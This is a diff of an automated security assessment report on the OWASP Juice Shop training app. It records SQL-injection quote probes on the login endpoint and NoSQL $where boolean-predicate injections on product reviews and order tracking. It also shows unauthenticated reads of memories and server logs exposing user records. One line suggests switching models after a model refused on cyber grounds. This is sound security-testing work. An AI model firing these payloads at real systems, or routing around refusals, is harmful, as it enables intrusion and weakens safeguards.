+| **12** | `POST /rest/user/login` | anonymous | 401, 26 bytes |
 | **13** | `POST /rest/user/login` | anonymous | 401, 26 bytes |
 | **14** | `POST /rest/user/login` | anonymous | 401, 26 bytes |
 | **15** | `POST /rest/user/login` | anonymous | 401, 26 bytes |
 | **16** | `POST /rest/user/login` | anonymous | 401, 26 bytes |
-| **17** | `POST /rest/user/login` | anonymous | 401, 26 bytes |
+
+##### Evidence images
+
+![Evidence image evidence/T-013-7c48fd266c1f723e-sql-injection-in-login-query-http-1.png](evidence/T-013-7c48fd266c1f723e-sql-injection-in-login-query-http-1.png)
+
+![Evidence image evidence/T-013-7c48fd266c1f723e-sql-injection-in-login-query-http-2.png](evidence/T-013-7c48fd266c1f723e-sql-injection-in-login-query-http-2.png)
+
 
 ##### Proof of concept
 
 ⟦…⟧ marks what the proof rests on. All requests and responses: `evidence/T-013-7c48fd266c1f723e-poc.har`.
 
+The test agent chose the steps, excerpts and marks below; the Verifier found each in the record. After them follow, as the Verifier shows them, the steps the verdict also rests on that the test agent left out: 8, 9, 10, 13, 14, 15, 16.
+
 ```text
-Excerpts composed by the Verifier: the test agent composed no presentation.
+Test agent's account: Sending a single quote in the login email field breaks the raw SQL query (engine error), while a balanced double-quote causes the normal failed-login response, proving req.body.email is concatenated unescaped into the SQL WHERE clause at routes/login.ts:34 (the sink the finding names). This is the control-character probe the Verifier uses to confirm SQL injection before a full UNION/boolean explo…
 ```
 
-**Control · step 7** (balanced "'") · `POST /rest/user/login` as anonymous → 401, 26 bytes
+**Attack · step 5** · `POST /rest/user/login` as anonymous → 500, 1449 bytes
 
 ```text
-engine error: no
+Test agent: Unauthenticated login POST with a single quote appended to the email, breaking the SQL string literal.
+Verifier's observation: engine error
+⟦email":"nonexistent_vrf03789013@example.com'"⟧: unbalanced quote injected into email, closing the SQL string literal early
 ```
 
 ```http
 POST /rest/user/login HTTP/1.1
-content-type: application/json
 
-{"password":"[credential withheld]","email":"⟦vrfa200ee89_nonexistent@test.com⟧'⟦'"}⟧
-
-HTTP/1.1 401 Unauthorized
-content-type: text/html; charset=utf-8
-
-Invalid email or password.
-```
-
-**Control · step 9** (balanced '"') · `POST /rest/user/login` as anonymous → 401, 26 bytes
-
-```text
-engine error: no
-```
-
-```http
-POST /rest/user/login HTTP/1.1
-content-type: application/json
-
-{"password":"[credential withheld]","email":"⟦vrfa200ee89_nonexistent@test.com\⟧"⟦\⟧""}
-
-HTTP/1.1 401 Unauthorized
-content-type: text/html; charset=utf-8
-
-Invalid email or password.
-```
-
-**Control · step 11** (balanced '`') · `POST /rest/user/login` as anonymous → 401, 26 bytes
-
-```text
-engine error: no
-```
-
-```http
-POST /rest/user/login HTTP/1.1
-content-type: application/json
-
-{"password":"[credential withheld]","email":"⟦vrfa200ee89_nonexistent@test.com``⟧"}
-
-HTTP/1.1 401 Unauthorized
-content-type: text/html; charset=utf-8
-
-Invalid email or password.
-```
-
-**Control · step 13** (balanced "'") · `POST /rest/user/login` as anonymous → 401, 26 bytes
-
-```text
-engine error: no
-```
-
-```http
-POST /rest/user/login HTTP/1.1
-content-type: application/json
-
-{"password":"[credential withheld]","email":"⟦vrfa200ee89_nonexistent@test.com⟧'⟦'"}⟧
-
-HTTP/1.1 401 Unauthorized
-content-type: text/html; charset=utf-8
-
-Invalid email or password.
-```
-
-**Control · step 15** (balanced '"') · `POST /rest/user/login` as anonymous → 401, 26 bytes
-
-```text
-engine error: no
-```
-
-```http
-POST /rest/user/login HTTP/1.1
-content-type: application/json
-
-{"password":"[credential withheld]","email":"⟦vrfa200ee89_nonexistent@test.com\⟧"⟦\⟧""}
-
-HTTP/1.1 401 Unauthorized
-content-type: text/html; charset=utf-8
-
-Invalid email or password.
-```
-
-**Control · step 17** (balanced '`') · `POST /rest/user/login` as anonymous → 401, 26 bytes
-
-```text
-engine error: no
-```
-
-```http
-POST /rest/user/login HTTP/1.1
-content-type: application/json
-
-{"password":"[credential withheld]","email":"⟦vrfa200ee89_nonexistent@test.com``⟧"}
-
-HTTP/1.1 401 Unauthorized
-content-type: text/html; charset=utf-8
-
-Invalid email or password.
-```
-
-**Attack · step 6** (syntax break "'") · `POST /rest/user/login` as anonymous → 500, 1449 bytes
-
-```text
-engine error: yes
-```
-
-```http
-POST /rest/user/login HTTP/1.1
-content-type: application/json
-
-{"password":"[credential withheld]","email":"⟦vrfa200ee89_nonexistent@test.com⟧'⟦"}⟧
+{"password":"[credential withheld]","⟦email":"nonexistent_vrf03789013@example.com'"⟧}
 
 HTTP/1.1 500 Internal Server Error
-content-type: text/html; charset=utf-8
 
-Visible text: Error OWASP Juice Shop (Express ^4.22.1) 500 Error at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27) at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50 at new Promise (<anonymous>) at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12) at /juice-shop/node_modules/sequelize/lib/sequeli
-[…] excerpt; full record in HAR
+[answer withheld from models; kept for the operator in the HAR file]
 ```
 
-**Attack · step 8** (syntax break '"') · `POST /rest/user/login` as anonymous → 401, 26 bytes
+**Control · step 6** · `POST /rest/user/login` as anonymous → 401, 26 bytes
 
 ```text
-engine error: no
+Test agent: Same request with the quote balanced (escaped), restoring valid SQL syntax; used to isolate the quote's effect.
+Verifier's observation: no engine error
+⟦email":"nonexistent_vrf03789013@example.com''"⟧: balanced quote control, SQL syntax stays valid
 ```
 
 ```http
 POST /rest/user/login HTTP/1.1
-content-type: application/json
 
-{"password":"[credential withheld]","email":"⟦vrfa200ee89_nonexistent@test.com\⟧"⟦"}⟧
+{"password":"[credential withheld]","⟦email":"nonexistent_vrf03789013@example.com''"⟧}
 
 HTTP/1.1 401 Unauthorized
-content-type: text/html; charset=utf-8
 
-Invalid email or password.
+[answer withheld from models; kept for the operator in the HAR file]
 ```
 
-**Attack · step 10** (syntax break '`') · `POST /rest/user/login` as anonymous → 401, 26 bytes
+**Control · step 7** · `POST /rest/user/login` as anonymous → 401, 26 bytes
 
 ```text
-engine error: no
+Test agent: Same request with a double-quote instead of a single quote, a character with no special meaning in this SQL string cont…
+Verifier's observation: no engine error
 ```
 
 ```http
 POST /rest/user/login HTTP/1.1
-content-type: application/json
 
-{"password":"[credential withheld]","email":"⟦vrfa200ee89_nonexistent@test.com`⟧"}
+{"password":"[credential withheld]","email":"nonexistent_vrf03789013@example.com\""}
 
 HTTP/1.1 401 Unauthorized
-content-type: text/html; charset=utf-8
 
-Invalid email or password.
+[answer withheld from models; kept for the operator in the HAR file]
 ```
 
-**Attack · step 12** (syntax break "'") · `POST /rest/user/login` as anonymous → 500, 1449 bytes
+**Attack · step 11** · `POST /rest/user/login` as anonymous → 500, 1449 bytes
 
 ```text
-engine error: yes
+Test agent: Repeat of the single-quote break, confirming the engine error is reproducible, not a one-off glitch.
+Verifier's observation: engine error
 ```
 
 ```http
 POST /rest/user/login HTTP/1.1
-content-type: application/json
 
-{"password":"[credential withheld]","email":"⟦vrfa200ee89_nonexistent@test.com⟧'⟦"}⟧
+{"password":"[credential withheld]","email":"nonexistent_vrf03789013@example.com'"}
 
 HTTP/1.1 500 Internal Server Error
-content-type: text/html; charset=utf-8
 
-Visible text: Error OWASP Juice Shop (Express ^4.22.1) 500 Error at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27) at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50 at new Promise (<anonymous>) at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12) at /juice-shop/node_modules/sequelize/lib/sequeli
-[…] excerpt; full record in HAR
+[answer withheld from models; kept for the operator in the HAR file]
 ```
 
-**Attack · step 14** (syntax break '"') · `POST /rest/user/login` as anonymous → 401, 26 bytes
+**Control · step 12** · `POST /rest/user/login` as anonymous → 401, 26 bytes
+
+```text
+Test agent: Repeat of the balanced single-quote control, confirming the stable non-error class.
+Verifier's observation: no engine error
+```
+
+```http
+POST /rest/user/login HTTP/1.1
+
+{"password":"[credential withheld]","email":"nonexistent_vrf03789013@example.com''"}
+
+HTTP/1.1 401 Unauthorized
+
+[answer withheld from models; kept for the operator in the HAR file]
+```
+
+**Control · step 8** (balanced '"') · `POST /rest/user/login` as anonymous → 401, 26 bytes
 
 ```text
 engine error: no
@@ -619,7 +539,7 @@ engine error: no
 POST /rest/user/login HTTP/1.1
 content-type: application/json
 
-{"password":"[credential withheld]","email":"⟦vrfa200ee89_nonexistent@test.com\⟧"⟦"}⟧
+{"password":"[credential withheld]","email":"⟦nonexistent_vrf03789013@example.com\⟧"⟦\⟧""}
 
 HTTP/1.1 401 Unauthorized
 content-type: text/html; charset=utf-8
@@ -627,7 +547,7 @@ content-type: text/html; charset=utf-8
 Invalid email or password.
 ```
 
-**Attack · step 16** (syntax break '`') · `POST /rest/user/login` as anonymous → 401, 26 bytes
+**Control · step 10** (balanced '`') · `POST /rest/user/login` as anonymous → 401, 26 bytes
 
 ```text
 engine error: no
@@ -637,7 +557,7 @@ engine error: no
 POST /rest/user/login HTTP/1.1
 content-type: application/json
 
-{"password":"[credential withheld]","email":"⟦vrfa200ee89_nonexistent@test.com`⟧"}
+{"password":"[credential withheld]","email":"⟦nonexistent_vrf03789013@example.com``⟧"}
 
 HTTP/1.1 401 Unauthorized
 content-type: text/html; charset=utf-8
@@ -645,7 +565,97 @@ content-type: text/html; charset=utf-8
 Invalid email or password.
 ```
 
-Cross-run key `routes/login.ts|CWE-89` · files: `evidence/T-013-7c48fd266c1f723e-exchanges.json`, `evidence/T-013-7c48fd266c1f723e-poc.har` · [test details](#details-t-013)
+**Control · step 14** (balanced '"') · `POST /rest/user/login` as anonymous → 401, 26 bytes
+
+```text
+engine error: no
+```
+
+```http
+POST /rest/user/login HTTP/1.1
+content-type: application/json
+
+{"password":"[credential withheld]","email":"⟦nonexistent_vrf03789013@example.com\⟧"⟦\⟧""}
+
+HTTP/1.1 401 Unauthorized
+content-type: text/html; charset=utf-8
+
+Invalid email or password.
+```
+
+**Control · step 16** (balanced '`') · `POST /rest/user/login` as anonymous → 401, 26 bytes
+
+```text
+engine error: no
+```
+
+```http
+POST /rest/user/login HTTP/1.1
+content-type: application/json
+
+{"password":"[credential withheld]","email":"⟦nonexistent_vrf03789013@example.com``⟧"}
+
+HTTP/1.1 401 Unauthorized
+content-type: text/html; charset=utf-8
+
+Invalid email or password.
+```
+
+**Attack · step 9** (syntax break '`') · `POST /rest/user/login` as anonymous → 401, 26 bytes
+
+```text
+engine error: no
+```
+
+```http
+POST /rest/user/login HTTP/1.1
+content-type: application/json
+
+{"password":"[credential withheld]","email":"⟦nonexistent_vrf03789013@example.com`⟧"}
+
+HTTP/1.1 401 Unauthorized
+content-type: text/html; charset=utf-8
+
+Invalid email or password.
+```
+
+**Attack · step 13** (syntax break '"') · `POST /rest/user/login` as anonymous → 401, 26 bytes
+
+```text
+engine error: no
+```
+
+```http
+POST /rest/user/login HTTP/1.1
+content-type: application/json
+
+{"password":"[credential withheld]","email":"⟦nonexistent_vrf03789013@example.com\⟧"⟦"}⟧
+
+HTTP/1.1 401 Unauthorized
+content-type: text/html; charset=utf-8
+
+Invalid email or password.
+```
+
+**Attack · step 15** (syntax break '`') · `POST /rest/user/login` as anonymous → 401, 26 bytes
+
+```text
+engine error: no
+```
+
+```http
+POST /rest/user/login HTTP/1.1
+content-type: application/json
+
+{"password":"[credential withheld]","email":"⟦nonexistent_vrf03789013@example.com`⟧"}
+
+HTTP/1.1 401 Unauthorized
+content-type: text/html; charset=utf-8
+
+Invalid email or password.
+```
+
+Cross-run key `routes/login.ts|CWE-89` · files: `evidence/T-013-7c48fd266c1f723e-exchanges.json`, `evidence/T-013-7c48fd266c1f723e-poc.har`, `evidence/T-013-7c48fd266c1f723e-sql-injection-in-login-query-http-1.png`, `evidence/T-013-7c48fd266c1f723e-sql-injection-in-login-query-http-2.png` · [test details](#details-t-013)
 
 #### ▫ T-013 · SQL injection in login query — routes/login.ts:34 · variant variant-002
 
@@ -664,31 +674,40 @@ Cross-run key `routes/login.ts|CWE-89`
 
 | Result | Severity | Weakness | Technical QA | Tested | In the assessment report |
 | --- | --- | --- | --- | --- | --- |
-| 🟨 **Undecided**, low confidence | 🟠 High, unchanged | CWE-943 · injection | clear | 2026-12-06 13:30 UTC | [F-031](../../../../../../results/juice-shop/appsec-assessment-juice-shop-standard.html#t-031) |
+| 🟨 **Undecided**, low confidence | 🟠 High, unchanged | CWE-943 · injection | needs-attention | 2026-12-06 16:01 UTC | [F-031](../../../../../../results/juice-shop/appsec-assessment-juice-shop-standard.html#t-031) |
 
-**Why not confirmed:** Prerequisite not met: the target did not show that noSqlCommandChallenge active (id passed as truncated string, enabling $where string injection) vs disabled (id cast with Number(), blocking injection): a non-numeric id yields 'Wrong Params' 400 if truncation/string path is active (invalid $where JS), or a 200 with empty data if Number()-cast to NaN is active.
+**Why not confirmed:** No proof: the test ran, but the true predicates produced an empty observation; choose a signal present when the condition holds.
 
 **Requests** (bold: the steps the verdict rests on)
 
 | Step | Request | Identity | Answer |
 | --- | --- | --- | --- |
-| **3** | `GET /rest/products/1/reviews` | anonymous | 200, 395 bytes |
-| **6** | `GET /rest/products/abc/reviews` | anonymous | 200, 30 bytes |
+| 2 | `GET /rest/products/1/reviews` | anonymous | 200, 395 bytes |
+| **5** | `GET /rest/products/1/reviews` | anonymous | 200, 395 bytes |
+| **6** | `GET /rest/products/1%20%26%26%20%28629756%3D%3D%3D629756%29/reviews` | anonymous | 200, 30 bytes |
+| **7** | `GET /rest/products/1%20%26%26%20%28629756%3D%3D%3D634150%29/reviews` | anonymous | 200, 30 bytes |
+| **8** | `GET /rest/products/1%20%26%26%20%28634150%21%3D%3D629756%29/reviews` | anonymous | 200, 30 bytes |
+| **9** | `GET /rest/products/1%20%26%26%20%28634150%21%3D%3D634150%29/reviews` | anonymous | 200, 30 bytes |
+| **10** | `GET /rest/products/1/reviews` | anonymous | 200, 395 bytes |
+| **11** | `GET /rest/products/1%20%26%26%20%28629756%3D%3D%3D629756%29/reviews` | anonymous | 200, 30 bytes |
+| **12** | `GET /rest/products/1%20%26%26%20%28629756%3D%3D%3D634150%29/reviews` | anonymous | 200, 30 bytes |
+| **13** | `GET /rest/products/1%20%26%26%20%28634150%21%3D%3D629756%29/reviews` | anonymous | 200, 30 bytes |
+| **14** | `GET /rest/products/1%20%26%26%20%28634150%21%3D%3D634150%29/reviews` | anonymous | 200, 30 bytes |
 
 ##### Proof of concept
 
 ⟦…⟧ marks what the proof rests on. All requests and responses: `evidence/T-031-cd7f81f9d819b038-poc.har`.
 
-The test agent chose the steps, excerpts and marks below; the Verifier found each in the record. It left out the excerpt of step 3, which is not an exact quote from its recorded answer.
+The test agent chose the steps, excerpts and marks below; the Verifier found each in the record. It left out the excerpt of step 5, which is not an exact quote from its recorded answer; mark 1, which is not in the answer shown of step 5. After them follow, as the Verifier shows them, the steps the verdict also rests on that the test agent left out: 10, 11, 12, 13, 14.
 
 ```text
-Test agent's account: Testing for CWE-943 $where injection in GET /rest/products/:id/reviews found no runtime proof that the id parameter reaches the MongoDB $where predicate as attacker-controlled JavaScript. A baseline numeric id returned the expected reviews, and a non-numeric id returned an empty success response rather than an error, which is consistent with the non-injectable Number()-cast code path (active when…
+Test agent's account: Attempted to prove $where JS predicate injection via the product id path parameter by sending repeated true/false boolean JS predicate pairs. All controls (true and false alike) returned an identical empty result set, differing from the baseline's nonempty result, so no behavioral split confirming predicate evaluation was observed; this is consistent with the id being cast via Number() (non-chall…
 ```
 
-**Normal request · step 3** · `GET /rest/products/1/reviews` as anonymous → 200, 395 bytes
+**Normal request · step 5** · `GET /rest/products/1/reviews` as anonymous → 200, 395 bytes
 
 ```text
-Test agent: Baseline request for product 1 reviews returns two seeded reviews
+Test agent: Baseline request with numeric id=1 returns 2 reviews
 ```
 
 ```http
@@ -698,14 +717,30 @@ HTTP/1.1 200 OK
 content-type: application/json; charset=utf-8
 ```
 
-**Control · step 6** · `GET /rest/products/abc/reviews` as anonymous → 200, 30 bytes
+**Attack · step 6** · `GET /rest/products/1%20%26%26%20%28629756%3D%3D%3D629756%29/reviews` as anonymous → 200, 30 bytes
 
 ```text
-Test agent: Non-numeric id returns 200 with empty data array instead of an error, suggesting Number()-cast path is active, not the …
+Test agent: True predicate control (1 && true) returns empty result instead of baseline reviews
+⟦"data":[]⟧: True predicate control collapses to empty, same as false control
 ```
 
 ```http
-GET /rest/products/abc/reviews HTTP/1.1
+GET /rest/products/1 && (629756===629756)/reviews HTTP/1.1
+
+HTTP/1.1 200 OK
+content-type: application/json; charset=utf-8
+
+{"status":"success",⟦"data":[]⟧}
+```
+
+**Control · step 7** · `GET /rest/products/1%20%26%26%20%28629756%3D%3D%3D634150%29/reviews` as anonymous → 200, 30 bytes
+
+```text
+Test agent: False predicate control returns the same empty result as the true control
+```
+
+```http
+GET /rest/products/1 && (629756===634150)/reviews HTTP/1.1
 
 HTTP/1.1 200 OK
 content-type: application/json; charset=utf-8
@@ -713,22 +748,125 @@ content-type: application/json; charset=utf-8
 {"status":"success","data":[]}
 ```
 
-Cross-run key `routes/showproductreviews.ts|CWE-943` · files: `evidence/T-031-cd7f81f9d819b038-poc.har` · [test details](#details-t-031)
+**Attack · step 8** · `GET /rest/products/1%20%26%26%20%28634150%21%3D%3D629756%29/reviews` as anonymous → 200, 30 bytes
+
+```text
+Test agent: Second true predicate pair, repeated
+```
+
+```http
+GET /rest/products/1 && (634150!==629756)/reviews HTTP/1.1
+
+HTTP/1.1 200 OK
+content-type: application/json; charset=utf-8
+
+{"status":"success","data":[]}
+```
+
+**Control · step 9** · `GET /rest/products/1%20%26%26%20%28634150%21%3D%3D634150%29/reviews` as anonymous → 200, 30 bytes
+
+```text
+Test agent: Second false predicate pair, repeated
+```
+
+```http
+GET /rest/products/1 && (634150!==634150)/reviews HTTP/1.1
+
+HTTP/1.1 200 OK
+content-type: application/json; charset=utf-8
+
+{"status":"success","data":[]}
+```
+
+**Normal request · step 10** (baseline input) · `GET /rest/products/1/reviews` as anonymous → 200, 395 bytes
+
+```http
+GET /rest/products/1/reviews HTTP/1.1
+
+HTTP/1.1 200 OK
+content-type: application/json; charset=utf-8
+
+{"status":"success","data":[{"message":"One of my favorites!","author":"admin@juice-sh.op","product":1,"likesCount":0,"likedBy":[],"_id":"4tALjfwuYYvnb9yjG","liked":true},{"message":"Great! We'll have an apple party. Everyone brings an apple and - STUFFS IT DOWN EACH OTHER'S THROAT!","author":"basil@juice-sh.op","product":1,"likesCount":0,"likedBy":[],"_id":"R49NunjCBw4xGgu5C","liked":true}]}
+```
+
+**Attack · step 11** (true condition) · `GET /rest/products/1%20%26%26%20%28629756%3D%3D%3D629756%29/reviews` as anonymous → 200, 30 bytes
+
+```text
+Compared with the false condition in step 12: same status 200, the same /data (0 entries).
+```
+
+```http
+GET /rest/products/1%20%26%26%20%28629756%3D%3D%3D629756%29/reviews HTTP/1.1
+
+HTTP/1.1 200 OK
+content-type: application/json; charset=utf-8
+
+{"status":"success","data":[]}
+```
+
+**Attack · step 12** (false condition) · `GET /rest/products/1%20%26%26%20%28629756%3D%3D%3D634150%29/reviews` as anonymous → 200, 30 bytes
+
+```text
+Compared with the normal request in step 5: same status 200; /data has 2 entries there and 0 entries here.
+```
+
+```http
+GET /rest/products/1%20%26%26%20%28629756%3D%3D%3D634150%29/reviews HTTP/1.1
+
+HTTP/1.1 200 OK
+content-type: application/json; charset=utf-8
+
+{"status":"success","data":[]}
+```
+
+**Attack · step 13** (true condition, second form) · `GET /rest/products/1%20%26%26%20%28634150%21%3D%3D629756%29/reviews` as anonymous → 200, 30 bytes
+
+```text
+Compared with the false condition, second form in step 14: same status 200, the same /data (0 entries).
+```
+
+```http
+GET /rest/products/1%20%26%26%20%28634150%21%3D%3D629756%29/reviews HTTP/1.1
+
+HTTP/1.1 200 OK
+content-type: application/json; charset=utf-8
+
+{"status":"success","data":[]}
+```
+
+**Attack · step 14** (false condition, second form) · `GET /rest/products/1%20%26%26%20%28634150%21%3D%3D634150%29/reviews` as anonymous → 200, 30 bytes
+
+```text
+Compared with the normal request in step 5: same status 200; /data has 2 entries there and 0 entries here.
+```
+
+```http
+GET /rest/products/1%20%26%26%20%28634150%21%3D%3D634150%29/reviews HTTP/1.1
+
+HTTP/1.1 200 OK
+content-type: application/json; charset=utf-8
+
+{"status":"success","data":[]}
+```
+
+Cross-run key `routes/showproductreviews.ts|CWE-943` · files: `evidence/T-031-cd7f81f9d819b038-poc.har`, `evidence/T-031-cd7f81f9d819b038-nosql-where-injection-in-product-reviews-http-1.png`, `evidence/T-031-cd7f81f9d819b038-nosql-where-injection-in-product-reviews-http-2.png` · [test details](#details-t-031)
 
 <a id="t-032"></a>
 #### 🟨 T-032 · NoSQL $where injection in order tracking — routes/trackOrder.ts:18
 
 | Result | Severity | Weakness | Technical QA | Tested | In the assessment report |
 | --- | --- | --- | --- | --- | --- |
-| 🟨 **Undecided**, low confidence | 🟠 High, unchanged | CWE-943 · injection | clear | 2026-12-06 13:33 UTC | [F-032](../../../../../../results/juice-shop/appsec-assessment-juice-shop-standard.html#t-032) |
+| 🟨 **Undecided**, low confidence | 🟠 High, unchanged | CWE-943 · injection | needs-attention | 2026-12-06 16:03 UTC | [F-032](../../../../../../results/juice-shop/appsec-assessment-juice-shop-standard.html#t-032) |
 
-**Why not confirmed:** No proof: the agent's negative verdict failed the proof check: step 2 precedes every plan; cite the controls of declared experiments.
+**Why not confirmed:** Agent's assessment: Source confirms id is spliced into a $where JS predicate without sanitization when the challenge flag is off (step 1), and route mapping is confirmed (step 5).
 
 **Requests** (bold: the steps the verdict rests on)
 
 | Step | Request | Identity | Answer |
 | --- | --- | --- | --- |
-| **2** | `GET /rest/track-order/abc'` | anonymous | 200, 47 bytes |
+| **7** | `GET /rest/track-order/vrf528412ff-test%27` | anonymous | 200, 60 bytes |
+| 8 | `GET /rest/order-history` | account-1 | 200, 30 bytes |
+| **10** | `GET /rest/order-history` | admin-1 | 200, 594 bytes |
 
 ##### Proof of concept
 
@@ -738,805 +876,380 @@ Cross-run key `routes/showproductreviews.ts|CWE-943` · files: `evidence/T-031-c
 Excerpts composed by the Verifier: the test agent composed no presentation.
 ```
 
-**Step 2** · `GET /rest/track-order/abc'` as anonymous → 200, 47 bytes
+**Step 7** · `GET /rest/track-order/vrf528412ff-test%27` as anonymous → 200, 60 bytes
 
 ```http
-GET /rest/track-order/abc' HTTP/1.1
+GET /rest/track-order/vrf528412ff-test%27 HTTP/1.1
 
 HTTP/1.1 200 OK
 content-type: application/json; charset=utf-8
 
-{"status":"success","data":[{"orderId":"abc"}]}
+{"status":"success","data":[{"orderId":"vrf528412ff-test"}]}
 ```
 
-Cross-run key `routes/trackorder.ts|CWE-943` · files: `evidence/T-032-6320ba72422a885d-poc.har` · [test details](#details-t-032)
+**Step 10** · `GET /rest/order-history` as admin-1 → 200, 594 bytes
+
+```http
+GET /rest/order-history HTTP/1.1
+authorization: [identity admin-1]
+
+HTTP/1.1 200 OK
+content-type: application/json; charset=utf-8
+
+{"status":"success","data":[{"orderId":"5267-8c9094755e9541d1","email":"*dm*n@j**c*-sh.*p","totalPrice":8.96,"bonus":0,"products":[{"quantity":3,"name":"Apple Juice (1000ml)","price":1.99,"total":5.97,"bonus":0},{"quantity":1,"name":"Orange Juice (1000ml)","price":2.99,"total":2.99,"bonus":0}],"eta":"5","delivered":false,"_id":"nLyEeDsMWKnXaJvth"},{"orderId":"5267-25611c76f4017def","email":"*dm*n@j**c*-sh.*p","totalPrice":26.97,"bonus":3,"products":[{"quantity":3,"name":"Eggfruit Juice (500ml)","price":8.99,"total":26.97,"bonus":3}],"eta":"0","delivered":true,"_id":"cDvoQfLXtQeitigwp"}]}
+```
+
+Cross-run key `routes/trackorder.ts|CWE-943` · files: `evidence/T-032-6320ba72422a885d-poc.har`, `evidence/T-032-6320ba72422a885d-nosql-where-injection-in-order-tracking-http-1.png` · [test details](#details-t-032)
 
 <a id="t-091"></a>
 #### 🟨 T-091 · NoSQL operator injection in review like — routes/likeProductReviews.ts:35
 
 | Result | Severity | Weakness | Technical QA | Tested | In the assessment report |
 | --- | --- | --- | --- | --- | --- |
-| 🟨 **Undecided**, low confidence | 🟡 Medium, unchanged | CWE-943 · injection | needs-attention | 2026-12-06 13:34 UTC | [F-091](../../../../../../results/juice-shop/appsec-assessment-juice-shop-standard.html#t-091) |
+| 🟨 **Undecided**, low confidence | 🟡 Medium, unchanged | CWE-943 · injection | clear | 2026-12-06 16:07 UTC | [F-091](../../../../../../results/juice-shop/appsec-assessment-juice-shop-standard.html#t-091) |
 
-**Why not confirmed:** Model refused to answer: Claude CLI call failed: model_refused (cyber, exit 1). Another model (--model) or a new run may get further.
-
-Cross-run key `routes/likeproductreviews.ts|CWE-943` · [test details](#details-t-091)
-
-### Access control
-
-<a id="t-041"></a>
-#### 🟥 T-041 · Unauthenticated memories listing joins full user records — routes/memory.ts:24
-
-| Result | Severity | Weakness | Technical QA | Tested | In the assessment report |
-| --- | --- | --- | --- | --- | --- |
-| 🟥 **Verified**, medium confidence | **🟠 High → 🔴 Critical** | CWE-200 · access control | clear | 2026-12-06 13:38 UTC | [F-041](../../../../../../results/juice-shop/appsec-assessment-juice-shop-standard.html#t-041) |
-
-**What the test showed:** Exposure of sensitive information, because without a login, GET /rest/memories returns the same answer as for account-1.
-
-- ✓ **Access shown:** without login got the answer of step 2, identical as compared in code (step 3).
-- ✓ **Control:** random path next to it, without login: 500 (step 4), so the target does not answer every path alike.
-- ✓ **Rule:** The request requires a signed-in account. Source: assumed by the Verifier for finding T-041; no rule was declared for the request.
-
-Confirmed: the access violates the rule.
-
-- **Limits:** The access comparison and its expected restriction are recorded separately.
-- **Rating changed:** confirmed with a checked proof: likelihood Medium → High, severity High → Critical.
-- **Application screenshot:** none, the proof browser is unavailable.
-
-**Requests** (bold: the steps the proof rests on)
-
-| Step | Request | Identity | Answer |
-| --- | --- | --- | --- |
-| **2** | `GET /rest/memories` | account-1 | 200, 6183 bytes |
-| **3** | `GET /rest/memories` | anonymous | 200, 6183 bytes |
-| **4** | `GET /rest/vrfae975f264ae96c2b` | anonymous | 500, 2450 bytes |
-
-##### Proof of concept
-
-⟦…⟧ marks what the proof rests on. All requests and responses: `evidence/T-041-poc.har`.
-
-The test agent chose the steps, excerpts and marks below; the Verifier found each in the record. It left out the excerpt of step 2, whose answer is withheld or not kept; the excerpt of step 4, whose answer is withheld or not kept; mark 3, which is not in the answer shown of step 3.
-
-```text
-Test agent's account: The attacker sent GET /rest/memories with no credentials and got the full memory list with joined user records (emails, roles, deluxe token), matching the signed-in response in size and ETag. The signed-in-only restriction is the Verifier's assumption, not declared by the application.
-```
-
-**Control · step 2** · `GET /rest/memories` as account-1 → 200, 6183 bytes
-
-```text
-Test agent: Signed-in account-1 requests the memory list (200, 6183 bytes, body not kept)
-```
-
-```http
-GET /rest/memories HTTP/1.1
-
-HTTP/1.1 200 OK
-
-[body not kept: compared in code only (VER-057)]
-```
-
-**Attack · step 3** · `GET /rest/memories` as anonymous → 200, 6183 bytes
-
-```text
-Test agent: Anonymous request, no authorization header, returns the same list with user records
-⟦GET /rest/memories HTTP/1.1⟧: No authorization header was sent
-⟦"role":"admin"⟧: Joined user record exposes account role
-```
-
-```http
-⟦GET /rest/memories HTTP/1.1⟧
-
-HTTP/1.1 200 OK
-content-type: application/json; charset=utf-8
-
-"email":"bjoern.kimminich@gmail.com","password":"[credential withheld]",⟦"role":"admin"⟧
-```
-
-**Control · step 4** · `GET /rest/vrfae975f264ae96c2b` as anonymous → 500, 2450 bytes
-
-```text
-Test agent: Anonymous request to a random /rest path returns 500, so the 200 is specific to /rest/memories
-```
-
-```http
-GET /rest/vrfae975f264ae96c2b HTTP/1.1
-
-HTTP/1.1 500 Internal Server Error
-
-[body not kept: compared in code only (VER-057)]
-```
-
-Cross-run key `routes/memory.ts|CWE-200` · files: `evidence/T-041-exchanges.json`, `evidence/T-041-poc.har` · [test details](#details-t-041)
-
-<a id="t-042"></a>
-#### 🟥 T-042 · Unauthenticated access to server log files — server.ts:306
-
-| Result | Severity | Weakness | Technical QA | Tested | In the assessment report |
-| --- | --- | --- | --- | --- | --- |
-| 🟥 **Verified**, medium confidence | 🟠 High, unchanged | CWE-200 · access control | clear | 2026-12-06 13:39 UTC | [F-042](../../../../../../results/juice-shop/appsec-assessment-juice-shop-standard.html#t-042) |
-
-**What the test showed:** Exposure of sensitive information, because without a login, GET /support/logs/access.log.2026-12-06 returns the same answer as for account-1.
-
-- ✓ **Access shown:** without login got the answer of step 6, identical as compared in code (step 7).
-- ✓ **Control:** random path next to it, without login: 404 (step 8), so the target does not answer every path alike.
-- ✓ **Rule:** The request requires a signed-in account. Source: assumed by the Verifier for finding T-042; no rule was declared for the request.
-
-Confirmed: the access violates the rule.
-
-- **Limits:** The access comparison and its expected restriction are recorded separately.
-- **Application screenshot:** none, the proof browser is unavailable.
-
-**Requests** (bold: the steps the proof rests on)
-
-| Step | Request | Identity | Answer |
-| --- | --- | --- | --- |
-| **6** | `GET /support/logs/access.log.2026-12-06` | account-1 | 200, 5189 bytes |
-| **7** | `GET /support/logs/access.log.2026-12-06` | anonymous | 200, 5189 bytes |
-| **8** | `GET /support/logs/vrf35833f3fd1a05dfc` | anonymous | 404, 1054 bytes |
-
-##### Proof of concept
-
-⟦…⟧ marks what the proof rests on. All requests and responses: `evidence/T-042-poc.har`.
-
-The test agent chose the steps, excerpts and marks below; the Verifier found each in the record.
-
-```text
